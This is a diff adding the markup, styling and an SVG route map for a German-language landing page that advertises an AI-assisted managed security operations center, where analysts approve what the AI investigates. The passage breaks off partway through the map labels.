@@ -1,0 +1,242 @@
+<!DOCTYPE html>
+<html lang="de"><head><meta charset="utf-8">
+<title>AI SOC Website</title>
+<meta name="claude:search" content="Deutschsprachige Website, die ein KI-gestütztes Security Operations Center vorstellt. Eine Landkarte zeigt den Weg eines Alarms durch Sysmon, Tetragon, Wazuh, Graylog, CoPilot, Talon und Velociraptor; ein Beispielfall lässt sich durchklicken und freigeben. Landingpage, Produktseite, Managed SOC.">
+<meta name="description" content="AI SOC auf Basis von Wazuh, Graylog, SOCFortress CoPilot, Talon und Velociraptor, mit eigenen Erkennungsregeln sowie Sysmon und Tetragon auf den Endpunkten.">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<style>
+@font-face{font-family:Overpass;src:url(fonts/overpass.woff2) format("woff2");font-weight:100 900;font-display:swap}
+@font-face{font-family:"Overpass Mono";src:url(fonts/overpass-mono.woff2) format("woff2");font-weight:300 700;font-display:swap}
+:root{color-scheme:light dark;
+--sea:light-dark(#bfe3ee,#0d1c24);--land:light-dark(#fbfbf2,#16303a);--ink:light-dark(#13242e,#eaf3f2);--soft:light-dark(#3f5561,#a9c0c6);
+--brown:light-dark(#a8551b,#d99a63);--route:light-dark(#d6127e,#ff5cad);--btn:#c70f74;--line:light-dark(#13242e33,#eaf3f233);--deep:light-dark(#13242e,#07131a)}
+:root[data-theme=light]{color-scheme:light}:root[data-theme=dark]{color-scheme:dark}
+*{box-sizing:border-box;min-width:0}
+html{scroll-behavior:smooth;scroll-padding-top:16px}
+body{margin:0;background:var(--land);color:var(--ink);font:17px/1.55 Overpass,"Segoe UI",sans-serif;overflow-x:clip}
+h1,h2,h3{font-weight:800;line-height:1.08;margin:0;letter-spacing:-.015em;text-wrap:balance}
+h1{font-size:clamp(36px,4.3vw,56px)}h2{font-size:clamp(30px,3.4vw,44px);max-width:19em}h3{font-size:22px}
+p{margin:0;max-width:64ch}a{color:inherit}
+.band{padding:clamp(48px,6vw,88px) max(5vw,16px,calc((100vw - 1240px)/2))}
+.lead{font-size:19px;margin-top:16px;color:var(--soft)}
+.btn,button{font:700 17px/1.2 Overpass,sans-serif;min-height:48px;padding:13px 22px;border-radius:4px;border:2px solid var(--btn);background:var(--btn);color:#fff;cursor:pointer;text-decoration:none;display:inline-block}
+.btn:hover,button:hover{filter:brightness(1.1)}
+button[hidden]{display:none}
+.alt{background:transparent;color:var(--ink);border-color:var(--ink)}
+:focus-visible{outline:3px solid var(--route);outline-offset:3px}
+/* Kopf */
+.hero{background:var(--sea);display:grid;grid-template-columns:minmax(0,43fr) minmax(0,57fr)}
+.legend{padding:28px 32px 48px max(5vw,16px,calc((100vw - 1240px)/2));display:flex;flex-direction:column}
+nav{display:flex;flex-wrap:wrap;gap:0 22px;align-items:center}
+nav b{font-size:24px;font-weight:900;letter-spacing:-.02em;margin-right:auto}
+nav a{display:inline-flex;align-items:center;min-height:44px;text-underline-offset:5px;text-decoration-thickness:1px}
+.pitch{margin-block:auto;padding-block:40px}.pitch .lead{color:var(--ink)}
+.acts{display:flex;flex-wrap:wrap;gap:12px;margin-top:28px}
+.map{min-height:clamp(600px,46vw,860px)}
+.map svg{display:block;width:100%;height:100%}
+svg text{font:800 20px Overpass,sans-serif;fill:var(--ink);paint-order:stroke;stroke:var(--land);stroke-width:6px;stroke-linejoin:round}
+svg .r{font-weight:500;font-size:15px}
+.dot{fill:var(--land);stroke:var(--ink);stroke-width:4}
+.way{fill:none;stroke:var(--route);stroke-width:6;stroke-linecap:round;stroke-linejoin:round}
+.pulse{stroke:var(--land);stroke-width:2.5;stroke-dasharray:2 26;animation:go 2.4s linear infinite}
+@keyframes go{to{stroke-dashoffset:-56}}
+/* Fall */
+.pick{display:flex;flex-wrap:wrap;gap:10px;margin:28px 0}
+.pick button{background:transparent;color:var(--ink);border-color:var(--ink)}
+.pick button[aria-pressed=true]{background:var(--ink);color:var(--land)}
+.case{display:grid;grid-template-columns:minmax(0,7fr) minmax(0,5fr);border:2px solid var(--ink);border-radius:6px;overflow:hidden}
+.steps{list-style:none;margin:0;padding:12px 28px 20px}
+.steps li{display:grid;grid-template-columns:128px minmax(0,1fr);gap:4px 20px;padding:16px 0;border-top:1px solid var(--line)}
+.steps li:first-child{border:0}.steps b{font-weight:800}
+code{font:15px/1.5 "Overpass Mono",Consolas,monospace;overflow-wrap:anywhere}
+.steps code{display:block;color:var(--brown);margin-top:3px}
+.gate{background:var(--sea);padding:28px;display:flex;flex-direction:column;gap:16px}
+.gate dl{margin:0;display:grid;grid-template-columns:auto minmax(0,1fr);gap:8px 18px}dt{color:var(--soft)}dd{margin:0;font-weight:700;overflow-wrap:anywhere}
+.gate .acts{margin-top:auto}.out{min-height:3.2em;font-weight:600}
+.note{font-size:15px;color:var(--soft);margin-top:14px}
+/* Stack */
+.sea{background:var(--sea)}
+.stack7{margin-top:36px;border-top:2px solid var(--ink)}
+.stack7 article{display:grid;grid-template-columns:minmax(0,4fr) minmax(0,8fr);gap:6px 32px;padding:20px 0;border-bottom:1px solid var(--line)}
+.stack7 h3{font-size:clamp(24px,2.6vw,34px)}
+.stack7 span{font-size:17px;letter-spacing:0;display:block;color:var(--route);font-weight:700;margin-top:4px}
+:root .sea .stack7 span{color:light-dark(#a80c62,#ff7fbf)}
+/* Regeln */
+.two{display:grid;grid-template-columns:repeat(2,minmax(0,1fr));gap:28px;margin-top:36px}
+.two>div{display:flex;flex-direction:column;gap:8px}
+pre{margin:14px 0 0;background:#13242e;color:#eef5f2;padding:20px;border-radius:6px;overflow-x:auto;flex:1;tab-size:2}
+pre code{font-size:14px;font-variant-ligatures:none;overflow-wrap:normal}pre i{font-style:normal;color:#ff8cc6}
+/* Kontrolle */
+.ctl{background:#c70f74;color:#fff}.ctl .lead{color:#fff}.ctl .lv{display:grid;grid-template-columns:repeat(4,minmax(0,1fr));margin-top:40px;align-items:end;gap:6px}
+.lv div{background:#fff;color:#13242e;padding:18px;display:flex;flex-direction:column;gap:8px;justify-content:flex-start}
+.lv h3{font-size:24px}.lv p{font-size:16px;line-height:1.45}
+.facts{display:grid;grid-template-columns:repeat(3,minmax(0,1fr));gap:28px;margin-top:40px}.facts h3{margin-bottom:8px}
+/* Anschluss + Kontakt */
+.os{display:grid;grid-template-columns:repeat(3,minmax(0,1fr));gap:0 36px;margin-top:36px}
+.os div{border-top:2px solid var(--ink);padding-top:16px}.os ul{padding-left:20px;margin:12px 0 0}.os li{margin:6px 0}
+.cta{background:var(--sea)}.mail{font-size:clamp(22px,3vw,34px);font-weight:800;margin-top:24px;overflow-wrap:anywhere;text-underline-offset:6px;display:inline-block}
+footer{background:#13242e;color:#dfeaec;padding-block:28px!important;font-size:15px;display:flex;flex-wrap:wrap;gap:12px 32px;justify-content:space-between}
+footer a{display:inline-block;padding:10px 0;margin-right:20px}
+@media(max-width:1099px){.hero{grid-template-columns:minmax(0,1fr)}.legend{padding-right:max(5vw,16px);padding-bottom:28px}.pitch{padding-bottom:8px}.map{min-height:0;aspect-ratio:800/640}}
+@media(max-width:820px){.case,.two,.facts,.os{grid-template-columns:minmax(0,1fr)}.os{gap:28px}.ctl .lv{grid-template-columns:repeat(2,minmax(0,1fr));align-items:stretch}.lv div{min-height:0!important}}
+@media(max-width:600px){svg text{font-size:33px;stroke-width:9px}svg .r{display:none}.stack7 article,.steps li{grid-template-columns:minmax(0,1fr)}.steps{padding-inline:18px}.gate{padding:20px 18px}nav b{width:100%}.lv div{padding:14px}.lv h3{font-size:21px}}
+@media(prefers-reduced-motion:reduce){*{animation:none!important;scroll-behavior:auto!important}}
+</style></head><body>
+
+<header class="hero">
+<div class="legend">
+<nav aria-label="Hauptnavigation"><b>AI SOC</b><a href="#fall">Beispielfall</a><a href="#stack">Stack</a><a href="#kontrolle">Kontrolle</a><a href="#kontakt">Kontakt</a></nav>
+<div class="pitch">
+<h1>Die KI untersucht den Alarm. Ihre Analysten entscheiden.</h1>
+<p class="lead">Unser SOC verbindet Sysmon und Tetragon auf Ihren Systemen mit Wazuh, Graylog, SOCFortress CoPilot, Talon und Velociraptor. Zu einem Alarm bekommen Sie einen Bericht mit Belegen statt nur einer Meldung.</p>
+<div class="acts"><a class="btn" href="#kontakt">Gespräch vereinbaren</a><a class="btn alt" href="#fall">Beispielfall ansehen</a></div>
+</div></div>
+<div class="map"><svg viewBox="0 0 800 640" preserveAspectRatio="xMidYMid slice" role="img" aria-label="Karte: Sysmon und Tetragon melden an Wazuh, weiter über Graylog und CoPilot zu Talon. Nach der Freigabe durch einen Menschen führt der Weg über Velociraptor zurück zum Endpunkt.">
+<path d="M844 118L850 113L854 108L858 102L861 93L863 88L866 78L867 68L867 58L866 48L866 38L866 28L866 18L863 8L858 3L853 2L848 3L838 6L828 6L818 5L808 6L802 8L793 11L788 14L781 18L775 23L770 28L767 33L763 43L762 48L760 58L759 68L759 78L763 86L768 90L773 96L776 103L779 108L783 113L793 115L803 115L813 115L823 117L828 118L838 120L844 118ZM32 123L38 121L43 118L48 113L53 108L58 103L63 97L68 89L71 83L72 73L68 63L65 58L63 52L59 43L57 38L51 33L43 32L38 34L32 38L24 43L18 48L13 51L8 54L3 58L-5 63L-11 68L-14 73L-16 83L-15 93L-14 103L-12 108L-7 116L-2 120L8 122L13 123L23 123L32 123ZM215 378L218 373L218 366L213 370L209 378L215 378ZM204 643L212 638L217 633L222 628L226 623L232 618L238 614L243 612L253 612L258 613L268 617L278 617L288 616L298 615L308 616L315 618L321 618L328 615L333 612L339 608L346 603L353 599L358 596L366 593L373 590L381 588L388 585L390 578L390 568L390 558L389 548L389 538L388 531L383 523L378 518L375 513L372 508L372 498L373 493L378 486L384 483L393 482L398 484L403 488L408 493L418 495L428 494L438 493L444 498L448 507L450 513L457 518L458 518L468 515L473 512L481 508L488 506L493 511L495 518L498 523L508 525L518 523L528 524L535 528L540 533L546 538L553 541L560 543L568 544L575 548L581 553L586 558L593 562L598 564L608 565L618 565L623 568L630 573L638 573L643 570L648 565L653 561L658 557L666 553L673 550L683 551L688 555L693 561L698 566L703 569L712 573L718 574L723 578L728 583L733 588L738 593L748 597L753 598L763 599L772 603L778 606L788 604L793 598L796 593L799 588L803 582L808 576L813 571L818 567L823 562L828 557L833 548L833 543L832 538L828 532L820 528L815 523L813 516L809 508L807 503L802 498L793 494L787 493L779 488L776 483L773 473L769 468L763 463L753 465L748 468L738 468L742 458L745 453L748 447L751 438L753 431L754 423L756 413L757 403L758 398L757 393L757 383L758 375L761 368L767 363L773 361L783 359L788 355L790 348L788 340L783 333L781 328L780 318L779 308L778 302L773 293L768 288L763 283L760 278L758 270L756 263L754 253L753 244L750 238L748 232L744 223L743 213L744 203L746 193L748 188L752 178L754 173L758 163L758 158L758 148L755 143L749 138L746 133L744 123L743 114L739 108L733 106L723 107L718 108L708 109L702 108L696 103L690 98L683 96L675 98L668 98L661 98L653 93L648 88L643 83L638 80L628 78L623 77L613 73L608 68L603 64L598 62L588 60L578 60L568 59L563 57L553 54L543 56L538 58L531 63L523 68L518 70L513 73L503 75L493 75L483 73L473 73L463 76L458 79L453 84L448 91L444 98L442 103L438 113L435 118L431 123L425 128L418 130L409 128L404 123L400 118L396 113L388 109L379 108L373 106L364 103L358 98L353 95L343 96L338 99L332 103L326 108L320 113L313 117L308 119L298 120L288 118L283 117L273 117L268 118L258 122L253 125L248 129L243 137L239 143L237 148L233 157L230 163L226 168L223 173L218 179L213 184L208 190L203 197L200 203L198 213L198 223L200 233L203 238L208 247L210 253L212 263L213 268L214 278L216 288L218 293L223 298L228 304L232 313L233 318L235 328L238 337L243 339L253 340L259 343L264 348L268 354L271 363L275 368L283 372L288 374L293 379L296 388L296 398L295 408L293 413L288 418L281 423L273 427L268 431L263 434L256 438L250 438L247 433L248 428L249 418L249 408L243 403L235 408L229 413L223 416L213 416L208 408L206 403L207 393L209 388L208 379L203 386L198 389L188 393L183 393L174 393L168 389L163 385L158 380L151 378L143 376L133 374L127 373L118 368L113 364L108 362L98 361L91 363L83 366L78 369L73 373L68 379L63 385L58 391L53 396L48 400L43 404L36 408L31 413L31 423L31 433L32 443L33 448L34 458L38 466L41 473L45 478L48 483L51 493L53 499L54 508L56 518L58 523L63 532L65 538L68 544L69 553L70 563L72 573L75 578L83 580L90 583L97 588L101 593L105 598L113 602L118 604L128 606L133 608L140 613L145 618L151 623L158 626L165 628L173 629L179 633L185 638L191 643L198 644L204 643Z" fill="var(--land)" opacity=".45"/>
+<path d="M808 108L818 107L828 107L838 107L844 103L848 98L852 88L853 81L853 73L853 63L853 53L854 43L854 33L853 23L848 19L838 20L828 21L818 20L809 18L803 17L798 18L788 22L783 25L778 30L773 37L770 43L768 52L767 58L767 68L769 73L773 78L778 84L783 92L785 98L789 103L798 107L804 108L808 108ZM19 113L28 110L33 107L40 103L45 98L48 93L53 84L54 78L54 68L53 58L51 53L48 47L38 46L33 48L25 53L18 58L13 62L8 66L3 71L-2 77L-5 83L-7 93L-5 103L-2 108L3 113L13 114L19 113ZM206 628L213 623L218 618L223 614L228 610L233 607L243 603L248 602L258 602L263 604L270 608L278 609L288 608L293 607L303 604L308 602L318 598L323 597L333 596L343 593L348 591L355 588L363 584L368 580L373 576L378 568L380 563L381 553L380 543L378 535L373 529L368 523L365 518L363 510L361 503L360 493L358 483L353 480L343 478L338 473L337 468L339 463L344 458L352 458L358 462L360 468L365 473L373 473L378 472L388 470L398 470L406 473L413 477L418 480L428 481L436 478L443 474L448 470L453 467L463 467L467 473L469 478L473 484L483 487L491 488L498 490L503 496L506 503L509 508L517 513L523 514L533 516L538 519L543 523L548 528L553 533L563 536L569 538L578 540L583 543L588 548L594 553L603 555L613 554L618 552L626 548L633 543L638 541L648 539L658 541L668 540L678 539L688 541L693 544L698 551L702 558L708 561L713 564L723 567L728 570L733 575L738 581L743 585L748 588L758 588L763 586L771 583L776 578L780 573L783 568L788 560L791 553L794 548L798 540L800 533L801 523L798 513L793 508L788 507L781 508L773 508L768 507L763 500L758 493L753 490L743 492L738 494L728 495L722 493L718 485L716 478L713 468L710 463L703 458L698 453L697 448L698 443L703 436L708 432L718 430L723 434L728 438L733 437L738 432L741 423L742 413L740 403L739 393L741 383L743 374L745 368L748 361L752 353L756 348L759 343L763 338L768 328L769 323L769 313L768 305L763 298L758 293L755 288L753 280L751 273L750 263L748 253L746 248L743 240L739 233L738 225L737 218L737 208L738 198L738 193L739 183L738 173L735 168L732 163L730 153L730 143L729 133L728 126L721 123L717 123L708 124L698 124L693 122L688 117L683 112L673 108L664 108L658 106L650 103L645 98L639 93L633 88L628 86L618 84L613 82L606 78L599 73L593 69L588 67L578 67L573 68L563 68L558 67L548 66L541 68L533 71L528 73L519 78L513 80L505 83L498 84L488 84L478 83L468 85L462 88L457 93L453 100L449 108L448 113L445 123L443 130L438 136L433 139L423 141L413 141L403 138L398 133L394 128L390 123L383 118L378 117L368 117L358 115L351 113L343 111L337 113L328 118L323 121L318 123L308 127L303 128L293 129L283 128L278 126L268 127L263 129L257 133L252 138L248 144L243 153L241 158L238 164L233 173L230 178L226 183L222 188L218 193L213 200L209 208L208 214L208 221L209 228L213 236L215 243L217 253L218 258L219 268L221 278L223 283L228 288L233 294L238 302L240 308L243 316L246 323L252 328L258 330L263 333L269 338L273 343L278 352L282 358L288 361L293 365L298 369L302 378L303 383L306 393L308 399L313 406L318 411L322 418L324 423L325 433L323 443L319 448L313 453L308 455L303 458L293 462L288 463L283 460L278 453L273 452L268 454L261 458L253 461L243 461L237 458L233 450L229 443L226 438L218 433L213 432L204 428L200 423L197 418L193 411L188 406L178 403L173 402L164 398L158 393L153 388L148 384L141 383L133 381L123 379L118 376L110 373L103 370L93 371L88 373L82 378L76 383L72 388L68 394L63 400L58 406L53 412L49 418L45 423L43 429L41 438L40 448L42 458L45 463L48 468L53 475L55 483L57 493L58 498L60 508L63 515L66 523L69 528L73 535L74 543L77 553L78 558L83 566L88 570L93 573L99 578L104 583L108 588L113 593L123 597L128 599L138 602L143 606L148 610L153 614L158 618L168 620L178 621L183 623L193 627L198 629L206 628Z" fill="var(--land)" stroke="var(--brown)" stroke-width="2"/>
+<path d="M819 93L827 88L832 83L834 78L837 68L838 63L838 53L837 48L833 42L823 40L813 39L803 38L793 39L787 43L784 53L786 63L788 68L792 78L794 83L798 89L803 93L813 94L819 93ZM616 533L623 528L628 524L633 521L638 517L647 513L653 511L663 511L668 514L674 518L683 519L688 517L694 513L698 503L698 500L696 493L693 487L687 483L683 477L680 468L679 458L679 448L679 438L678 428L679 418L688 414L693 413L703 409L708 406L713 402L718 397L723 388L725 383L728 374L729 368L731 358L731 348L731 338L732 328L733 323L736 313L738 305L739 298L740 288L741 278L740 268L738 260L735 253L732 248L730 238L728 228L728 218L727 213L726 203L723 193L720 188L718 182L714 173L713 166L711 158L708 151L703 146L693 143L688 140L683 136L678 130L673 125L668 122L658 118L653 117L644 113L638 108L633 103L628 99L623 97L613 94L608 92L598 88L593 83L588 81L578 79L568 81L562 83L553 85L543 87L533 87L528 88L518 90L508 93L503 94L493 97L488 99L479 103L473 108L470 113L468 119L465 128L463 138L462 143L459 153L457 158L453 163L448 168L438 172L428 169L423 165L418 161L408 159L398 158L393 157L387 153L383 145L378 139L373 137L363 138L358 139L348 141L338 141L328 138L323 137L315 138L308 139L298 141L290 143L283 144L273 146L268 148L262 153L258 159L254 168L252 173L249 183L247 188L243 198L239 203L237 208L233 216L230 223L228 233L228 242L227 248L228 253L229 263L233 272L237 278L241 283L244 288L248 295L251 303L254 308L258 313L266 318L273 321L278 326L282 333L285 338L289 343L294 348L301 353L306 358L309 363L313 371L314 378L318 385L323 392L328 397L332 403L334 408L338 416L340 423L343 428L348 433L358 436L363 439L368 443L373 448L380 453L388 455L398 454L403 452L413 449L420 448L428 447L438 447L448 445L458 443L468 443L478 447L481 453L484 458L488 463L494 468L503 472L508 476L512 483L515 488L518 493L523 498L532 503L538 505L543 508L549 513L554 518L560 523L568 525L578 527L583 528L593 531L598 533L608 536L616 533ZM736 543L739 538L738 528L734 523L728 521L721 523L715 528L714 538L718 544L728 546L736 543ZM761 558L763 553L758 550L753 555L753 559L761 558ZM190 603L198 599L203 596L213 593L220 593L228 592L238 590L248 588L253 587L263 586L271 588L278 590L288 592L298 588L303 584L308 580L313 575L318 571L323 568L332 563L338 560L348 558L353 554L353 549L352 543L350 533L349 523L348 516L343 508L338 505L328 504L318 505L313 502L308 494L298 496L293 500L288 503L280 508L273 509L265 508L259 503L256 498L253 490L248 484L243 481L236 478L229 473L225 468L222 463L218 455L213 449L208 446L201 443L195 438L190 433L187 428L183 422L177 418L168 413L163 411L157 408L151 403L146 398L138 393L133 392L123 391L113 390L103 388L93 389L87 393L82 398L78 403L73 410L68 417L64 423L61 428L58 438L57 443L58 448L62 458L63 463L65 473L66 483L67 493L68 498L72 508L75 513L78 518L81 528L83 533L85 543L88 549L93 556L98 560L103 564L108 569L113 575L118 581L123 585L128 588L138 591L143 593L151 598L158 602L163 605L173 607L183 605L190 603Z" fill="var(--brown)" fill-opacity=".07" stroke="var(--brown)" stroke-opacity=".55" stroke-width="1"/>
+<path d="M584 513L593 510L599 508L608 504L618 503L623 502L633 500L640 498L648 493L653 490L658 485L662 478L664 473L665 463L663 453L661 448L658 442L653 433L652 428L651 418L653 408L654 403L658 397L663 392L669 388L678 384L683 382L693 378L698 375L703 370L705 363L707 353L709 348L711 338L713 330L715 323L718 314L720 308L723 301L725 293L727 283L726 273L724 263L723 256L721 248L721 238L720 228L719 218L718 210L714 203L712 198L708 188L706 183L703 173L701 168L698 162L693 157L685 153L678 148L674 143L669 138L664 133L658 129L653 127L643 123L638 120L633 115L628 111L622 108L613 104L604 103L598 101L590 98L583 94L573 93L563 95L557 98L548 101L543 103L533 104L523 103L518 102L512 103L503 105L497 108L489 113L484 118L481 123L478 129L475 138L473 148L472 153L469 163L468 168L463 177L458 181L453 184L444 188L438 190L431 193L423 195L413 194L408 189L403 184L395 183L391 183L383 183L378 181L372 178L368 169L363 163L358 160L348 159L338 159L331 158L323 154L318 152L308 150L298 152L293 154L284 158L278 162L273 168L270 173L267 178L263 187L260 193L258 199L253 208L251 213L248 219L244 228L242 233L239 243L240 253L243 261L247 268L251 273L253 278L257 288L259 293L263 298L268 303L278 307L283 310L288 315L292 323L295 328L300 333L307 338L313 341L318 347L320 353L322 363L324 368L328 376L333 382L338 387L341 393L344 398L347 408L350 413L354 418L363 422L368 424L376 428L383 432L388 436L393 438L398 437L408 433L413 430L418 427L426 423L433 420L443 420L448 423L458 426L468 427L476 428L483 429L488 433L493 440L497 448L502 453L508 456L513 459L518 464L522 473L524 478L528 483L533 488L542 493L548 495L553 498L558 503L563 508L571 513L578 513L584 513ZM186 588L193 584L198 580L203 577L212 573L218 571L228 571L234 573L243 573L249 573L258 569L263 565L268 560L271 553L271 543L268 534L263 531L257 528L252 523L248 514L245 508L243 502L238 495L233 491L228 487L222 483L218 476L213 468L209 463L203 458L198 454L193 451L188 446L183 440L178 433L173 429L168 426L160 423L153 419L148 415L143 410L138 406L128 403L118 405L110 408L103 412L98 418L94 423L91 428L88 435L84 443L82 448L79 458L78 466L77 473L77 483L78 488L81 498L84 503L88 511L89 518L91 528L93 533L96 543L100 548L106 553L112 558L116 563L120 568L125 573L132 578L138 580L148 582L153 583L161 588L168 591L178 591L186 588Z" fill="var(--brown)" fill-opacity=".07" stroke="var(--brown)" stroke-opacity=".55" stroke-width="1"/>
+<path d="M586 493L593 489L598 485L603 482L608 478L615 473L623 468L628 464L633 458L635 453L636 443L637 433L636 423L634 413L630 408L624 403L621 398L619 388L621 378L624 373L629 368L638 364L648 364L656 368L663 370L673 369L678 367L684 363L689 358L693 351L696 343L698 338L700 328L702 318L703 313L703 303L704 293L706 283L708 274L709 268L711 258L712 248L712 238L712 228L710 218L708 212L703 203L701 198L698 188L696 183L693 173L688 168L683 163L678 159L673 155L668 150L663 144L658 140L653 137L643 133L638 130L633 127L626 123L619 118L613 115L603 113L593 113L588 112L578 109L568 108L558 111L552 113L543 115L533 117L528 118L523 117L513 116L504 118L498 121L493 126L488 133L486 138L485 148L485 158L487 168L488 173L488 180L486 188L483 196L478 202L473 205L466 208L458 208L453 207L443 207L438 209L430 213L423 217L418 221L413 223L403 226L396 223L392 218L388 211L383 206L375 203L368 199L363 195L358 188L355 183L350 178L343 174L337 173L328 171L318 168L313 165L303 163L293 166L288 169L283 174L278 181L274 188L272 193L268 203L266 208L263 218L261 223L259 233L260 243L263 249L265 258L267 268L268 273L271 283L276 288L283 290L293 292L298 294L303 301L306 308L310 313L318 316L325 318L332 323L334 328L334 338L335 348L337 358L340 363L344 368L349 373L353 380L355 388L358 396L361 403L368 407L373 408L383 408L393 410L400 413L408 413L413 412L423 408L428 407L438 404L448 404L458 407L463 409L473 411L483 410L488 408L494 403L498 398L502 388L504 383L508 375L512 368L516 363L523 358L528 356L538 357L541 363L543 372L543 378L548 385L553 388L562 393L564 398L563 408L561 413L558 420L553 427L548 433L543 438L539 443L537 448L535 458L537 468L540 473L548 477L553 478L563 480L568 484L573 490L578 494L586 493ZM189 568L198 564L203 562L211 558L218 554L223 551L228 548L233 542L236 533L236 523L233 513L230 508L226 503L220 498L215 493L212 488L208 479L203 473L198 468L193 464L188 461L183 457L178 452L173 445L168 440L163 437L153 433L148 432L138 428L133 423L128 420L118 422L113 426L108 432L104 438L102 443L98 453L96 458L95 468L96 478L98 483L99 493L100 503L100 513L101 523L103 529L108 537L113 542L118 546L123 552L127 558L131 563L138 567L143 569L153 569L163 569L173 569L183 569L189 568Z" fill="var(--brown)" fill-opacity=".07" stroke="var(--brown)" stroke-opacity=".55" stroke-width="2"/>
+<path d="M429 393L438 392L448 390L458 388L463 387L473 386L478 383L482 373L483 366L484 358L486 348L488 342L493 333L498 328L503 325L513 325L518 328L528 328L533 326L538 323L543 318L548 313L553 307L559 303L568 301L573 303L578 308L582 318L586 323L593 325L603 326L608 328L615 333L619 338L624 343L633 346L643 346L653 345L663 344L673 343L678 340L681 333L682 323L683 317L684 308L686 298L688 290L690 283L693 277L696 268L698 263L701 253L703 246L703 238L703 231L700 223L698 215L695 208L693 198L691 193L688 183L684 178L679 173L673 168L668 163L663 158L659 153L653 148L648 144L643 142L633 138L628 136L623 132L615 128L608 125L598 125L588 126L580 128L573 128L568 127L558 125L548 126L542 128L533 130L523 132L518 134L509 138L505 143L503 150L502 158L501 168L500 178L499 188L498 198L497 203L493 212L488 216L483 219L476 223L468 227L463 229L457 233L449 238L443 242L438 244L428 244L418 243L408 244L398 244L390 243L384 238L381 233L378 227L373 221L368 217L360 213L354 208L351 203L348 197L343 190L338 187L328 184L318 183L313 182L303 180L295 183L289 188L287 193L284 203L284 213L285 223L286 233L286 243L286 253L288 260L293 265L303 266L312 268L318 272L321 278L323 283L328 288L338 292L343 294L348 298L351 308L352 318L353 323L355 333L358 338L363 343L368 350L370 358L371 368L372 378L375 383L383 385L393 384L403 384L411 388L418 391L425 393L429 393ZM155 553L163 549L168 547L176 543L183 540L193 539L203 539L209 538L215 533L217 523L213 516L208 509L204 503L203 497L199 488L196 483L191 478L183 474L178 471L172 468L168 462L163 456L158 452L148 451L143 453L137 458L133 464L128 473L125 478L123 483L118 493L117 498L114 508L115 518L118 523L124 528L129 533L133 538L138 547L143 552L148 553L155 553Z" fill="var(--brown)" fill-opacity=".07" stroke="var(--brown)" stroke-opacity=".55" stroke-width="1"/>
+<path d="M654 328L661 323L665 318L668 312L671 303L673 298L676 288L678 283L681 273L683 268L687 258L688 253L690 243L689 233L688 223L687 218L686 208L684 198L682 193L678 185L673 179L668 175L663 171L658 165L653 159L648 154L643 152L633 149L628 147L618 143L613 141L604 138L598 137L593 138L583 142L578 143L568 145L558 144L553 142L543 141L534 143L528 145L523 149L518 155L514 163L513 171L512 178L513 187L514 193L518 200L521 208L523 213L524 223L524 233L525 243L528 249L538 252L543 253L548 258L553 264L557 273L562 278L568 280L573 283L582 288L587 293L591 298L594 303L600 308L608 311L613 313L623 317L628 322L633 326L638 329L648 330L654 328ZM440 378L448 376L453 373L459 368L463 363L468 353L469 348L473 338L474 333L478 323L480 318L483 313L488 308L493 303L499 298L504 293L508 287L511 278L513 273L513 266L503 263L493 265L483 263L480 258L478 252L468 250L462 253L456 258L451 263L444 268L438 271L433 273L423 273L418 271L412 268L404 263L398 261L388 261L378 261L373 257L369 248L367 243L363 236L358 232L348 228L343 223L341 218L338 209L333 203L328 200L318 200L313 203L308 208L304 218L303 228L305 238L310 243L318 244L328 247L332 253L335 258L338 264L343 269L351 273L358 274L363 279L364 288L365 298L367 308L368 313L373 320L378 326L382 333L383 338L386 348L388 354L393 361L398 364L408 366L414 368L422 373L428 376L433 378L440 378ZM175 513L180 508L178 499L171 503L168 513L175 513Z" fill="var(--brown)" fill-opacity=".07" stroke="var(--brown)" stroke-opacity=".55" stroke-width="1"/>
+<path d="M648 308L654 303L658 297L660 288L661 278L663 268L664 263L667 253L669 248L672 238L673 233L675 223L676 213L675 203L673 196L668 190L663 185L658 181L653 175L648 168L643 164L638 161L628 159L618 159L610 158L603 155L593 154L583 156L577 158L568 161L560 163L553 164L543 163L533 167L531 173L532 183L533 188L535 198L536 208L537 218L538 223L543 231L548 235L553 239L558 245L562 253L565 258L568 263L574 268L583 272L588 275L593 279L598 285L603 292L608 296L613 298L623 300L632 303L638 305L644 308L648 308ZM448 353L451 343L449 333L447 328L444 318L443 308L441 303L438 296L428 293L418 294L408 294L399 293L393 289L390 298L393 303L395 313L396 323L398 332L399 338L403 344L408 348L418 350L428 351L433 353L443 355L448 353Z" fill="var(--brown)" fill-opacity=".07" stroke="var(--brown)" stroke-opacity=".55" stroke-width="2"/>
+<path d="M628 283L636 278L640 273L643 268L648 258L650 253L653 247L657 238L659 233L662 223L663 218L663 211L658 203L653 198L648 193L644 188L641 183L637 178L628 173L618 175L608 177L603 178L593 178L588 176L578 174L568 177L563 179L558 183L553 189L549 198L549 208L553 217L557 223L562 228L566 233L568 238L573 246L576 253L582 258L588 260L593 263L600 268L605 273L609 278L615 283L623 284L628 283Z" fill="var(--brown)" fill-opacity=".07" stroke="var(--brown)" stroke-opacity=".55" stroke-width="1"/>
+<path d="M615 243L619 238L621 228L623 218L623 213L623 205L618 198L613 197L608 199L598 203L593 205L588 209L583 218L582 223L583 232L585 238L589 243L598 245L608 245L615 243Z" fill="var(--brown)" fill-opacity=".07" stroke="var(--brown)" stroke-opacity=".55" stroke-width="1"/>
+<path class="way" id="w" d="M110 465C170 440 215 430 300 412M235 530C250 470 265 440 300 412C300 350 265 320 275 262C300 205 390 235 440 190C500 150 560 170 622 200C665 245 665 290 655 345C650 400 635 420 610 455"/>
+<path class="way" stroke-dasharray="2 14" d="M610 455C540 560 400 585 250 540"/>
+<path class="way pulse" d="M235 530C250 470 265 440 300 412C300 350 265 320 275 262C300 205 390 235 440 190C500 150 560 170 622 200C665 245 665 290 655 345C650 400 635 420 610 455"/>
+<circle class="dot" cx="110" cy="465" r="10"/><text x="52" y="438">Sysmon</text><text class="r" x="52" y="502">Windows</text>
+<circle class="dot" cx="235" cy="530" r="10"/><text x="212" y="573" text-anchor="end">Tetragon</text><text class="r" x="212" y="593" text-anchor="end">Linux</text>
+<circle class="dot" cx="300" cy="412" r="12"/><text x="322" y="410">Wazuh</text><text class="r" x="322" y="430">erkennt</text>
+<circle class="dot" cx="275" cy="262" r="12"/><text x="250" y="250" text-anchor="end">Graylog</text><text class="r" x="250" y="270" text-anchor="end">verarbeitet</text>
+<circle class="dot" cx="440" cy="190" r="12"/><text x="372" y="160">CoPilot</text><text class="r" x="452" y="222">führt den Fall</text>
